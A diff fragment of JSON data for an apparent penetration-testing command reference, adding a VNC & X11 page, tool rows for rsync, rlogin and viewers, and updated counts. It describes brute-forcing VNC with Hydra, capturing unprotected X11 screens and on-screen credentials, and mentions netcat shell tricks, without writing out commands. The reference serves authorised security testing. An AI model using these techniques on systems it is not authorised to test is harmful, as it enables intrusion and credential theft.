+         "Use `:6000` as the display"
+        ],
+        [
+         "X11 allows access",
+         "Screenshot and enumerate (Step 07)",
+         "Stop at `xdpyinfo`"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-troubleshooting",
+     "title": "Troubleshooting",
+     "rawTitle": "Troubleshooting",
+     "blocks": [
+      {
+       "type": "table",
+       "headers": [
+        "Symptom",
+        "Cause",
+        "Fix"
+       ],
+       "rows": [
+        [
+         "`No password configured`",
+         "VNC server has no auth",
+         "Connect and capture proof"
+        ],
+        [
+         "Viewer disconnects",
+         "Protocol or encoding mismatch",
+         "Try another viewer or `-encodings`"
+        ],
+        [
+         "Hydra finds nothing",
+         "Long password or lockout",
+         "Use an 8-character list"
+        ],
+        [
+         "`unable to open display`",
+         "X11 cookie required",
+         "Try another display or move on"
+        ],
+        [
+         "`xwd` empty file",
+         "Wrong display or access denied",
+         "Confirm with `xdpyinfo` first"
+        ]
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-evidence",
+     "title": "Evidence",
+     "rawTitle": "Evidence",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "The open ports and the VNC/X11 banners.",
+        "The VNC security type and how access was obtained.",
+        "A desktop screenshot showing host identity.",
+        "For X11: `xdpyinfo`/`xwininfo` output and the captured screen.",
+        "Any credential visible on screen (redacted in a shared report)."
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-references",
+     "title": "References",
+     "rawTitle": "References",
+     "blocks": [
+      {
+       "type": "ul",
+       "items": [
+        "`man vncviewer`, `man xdpyinfo`, `man xwd`.",
+        "RFC 6143, the RFB protocol:"
+       ]
+      }
+     ],
+     "tables": []
+    },
+    {
+     "id": "vnc-x11-verification-note",
+     "title": "Verification note",
+     "rawTitle": "Verification note",
+     "blocks": [
+      {
+       "type": "p",
+       "text": "VNC and X11 material is original to this page, with commands checked against the locally installed `vncviewer`, `xdpyinfo`, `xwininfo`, `xwd` and `hydra` help output. No display server was contacted, so every step is **Documented**. `ImageMagick` is not installed here; convert `screen.xwd` on a host that has it. RealVNC bypass and X11 access are version and configuration dependent."
+      }
+     ],
+     "tables": []
+    }
+   ],
+   "stepCount": 7,
+   "commandCount": 7
+  },
+  {
    "id": "4011e51238b581649211c0c5db9c94f8",
    "slug": "http",
    "title": "HTTP & HTTPS — Complete Command Reference",
@@ -27499,7 +28677,7 @@
         [
          "Documented",
          "Standard technique from the source handbook; not executed and not checked against an installed tool.",
-         "248"
+         "267"
         ]
        ]
       },
@@ -27526,6 +28704,15 @@
         "Used on"
        ],
        "rows": [
+        [
+         "**Berkeley r-services**",
+         "`rlogin`",
+         "rsh-client and rwho; `sudo apt install rsh-client rwho`",
+         "Kali / Linux",
+         "user",
+         "Host trust is controlled by ~/.rhosts and /etc/hosts.equiv; clients are absent from a default Kali install.",
+         "r-services"
+        ],
         [
          "**braa**",
          "`braa`",
@@ -27632,7 +28819,7 @@
          "Kali / Linux",
          "user; root for -sS, -sU, -O and most NSE scripts",
          "Checked on 7.99. --script names must exist in /usr/share/nmap/scripts.",
-         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
+         "Troubleshooting, Nmap, FTP, SSH, SMB, DNS, NFS, SMTP, SNMP, Databases, RDP, WinRM, IPMI, TFTP, POP3 & IMAP, Oracle TNS, Rsync, r-services, VNC & X11, HTTP & HTTPS, Active Directory, Tunneling & Pivoting"
         ],
         [
          "**Node.js**",
@@ -27687,6 +28874,15 @@
          "user",
          "Queries the portmapper; the server may hide programs behind a firewall even when 111 is open.",
          "NFS"
+        ],
+        [
+         "**rsync**",
+         "`rsync`",
+         "rsync; `sudo apt install rsync`",
+         "Kali / Linux",
+         "user",
+         "Daemon mode uses TCP 873; rsync over SSH uses port 22 and is a different path.",
+         "NFS, Rsync, r-services"
         ],
         [
          "**showmount**",
@@ -27768,6 +28964,24 @@
          "user",
          "UDP only; the non-interactive -c form must put -c last on the command line.",
          "TFTP"
+        ],
+        [
+         "**TigerVNC viewer**",
+         "`vncviewer`",
+         "tigervnc-viewer; `sudo apt install tigervnc-viewer`",
+         "Kali / Linux",
+         "user",
+         "Display :0 is TCP 5900; prefer a password file over putting the password on the command line.",
+         "VNC & X11"
+        ],
+        [
+         "**X11 utilities**",
+         "`xdpyinfo`",
+         "x11-utils; `sudo apt install x11-utils`",
+         "Kali / Linux",
+         "user",
+         "Display :0 maps to TCP 6000; access depends on the server xhost and authority policy.",
+         "VNC & X11"
         ]
        ]
       }
@@ -28184,7 +29398,7 @@
          "Kali / Linux",
          "user",
          "Rate limits and account lockout are real; check the password policy before spraying.",
-         "Databases, RDP, POP3 & IMAP, Passwords & Hashes"
+         "Databases, RDP, POP3 & IMAP, VNC & X11, Passwords & Hashes"
         ],
         [
          "**Inveigh**",
@@ -28421,7 +29635,7 @@
          "Kali / Linux",
          "user; root to bind low ports",
          "OpenBSD netcat has no -e; use mkfifo or the bash /dev/tcp trick. -w sets a timeout.",
-         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
+         "Troubleshooting, FTP, SMTP, Debug Ports, POP3 & IMAP, Rsync, r-services, VNC & X11, Exploit Research & Payload Handling, Shells & File Transfer, Tunneling & Pivoting"
         ],
         [
          "**netstat**",
@@ -28439,7 +29653,7 @@
          "Kali / Linux",
          "user",
          "-o PreferredAuthentications=none is the fast way to list allowed methods.",
-         "SSH, NFS, POP3 & IMAP, Tunneling & Pivoting"
+         "SSH, NFS, POP3 & IMAP, Rsync, Tunneling & Pivoting"
         ],
         [
          "**Plink**",
@@ -28538,7 +29752,7 @@
          "Kali / Linux",
          "user",
          "Legacy RSA/SHA-1 keys may be refused by newer servers; -m PEM helps old clients.",
-         "SSH"
+         "SSH, Rsync"
         ],
         [
          "**sshpass**",
@@ -29006,6 +30220,22 @@
    "label": "Oracle TNS"
   },
   {
+   "id": "rsync",
+   "label": "Rsync"
+  },
+  {
+   "id": "rservices",
+   "label": "r-services"
+  },
+  {
+   "id": "vnc",
+   "label": "VNC"
+  },
+  {
+   "id": "x11",
+   "label": "X11"
+  },
+  {
    "id": "impacket",
    "label": "Impacket"
   },
@@ -29101,9 +30331,9 @@
    "icon": "📡",
    "order": 30,
    "description": "One page per service: detect it, try anonymous access, enumerate it, exploit the misconfiguration and record the result.",
-   "pageCount": 15,
-   "stepCount": 138,
-   "commandCount": 152
+   "pageCount": 18,
+   "stepCount": 157,
+   "commandCount": 174
   },
   {
    "id": "web",
